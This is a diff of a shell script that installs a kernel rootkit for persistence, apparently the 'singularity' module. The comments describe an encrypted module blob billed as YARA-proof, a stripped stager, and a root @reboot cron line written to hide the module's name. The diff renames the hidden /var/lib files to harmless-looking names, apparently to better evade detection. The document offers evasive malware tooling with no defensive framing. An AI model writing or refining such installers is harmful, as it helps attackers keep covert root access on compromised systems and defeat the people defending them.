@@ -2,8 +2,8 @@
 # Persistence v3 installer — encrypted blob + stager + cron trigger
 #
 # Disk artifacts (all innocuous names, no rootkit strings):
-#   /var/lib/.system_cache_data    ← chacha20-encrypted .ko (YARA-proof)
-#   /var/lib/.config_helper        ← generic stager binary (~14KB, stripped)
+#   /var/lib/.cache_sysdata    ← chacha20-encrypted .ko (YARA-proof)
+#   /var/lib/.cache_helper        ← generic stager binary (~14KB, stripped)
 #   root crontab: 1 line @reboot trigger (no "singularity" in the line)
 #
 # After module arms: the .ko and conf are NOT on disk in plaintext.
@@ -17,8 +17,8 @@ set -e
 KO_SRC="${1:?usage: $0 <path/to/singularity.ko>}"
 SCRIPT_DIR="$(cd "$(dirname "$0")" && pwd)"
 
-BLOB_PATH="/var/lib/.system_cache_data"
-STAGER_PATH="/var/lib/.config_helper"
+BLOB_PATH="/var/lib/.cache_sysdata"
+STAGER_PATH="/var/lib/.cache_helper"
 CRON_TAG="# SYS_CACHE_INIT"
 
 echo "[*] persistence v3 install"
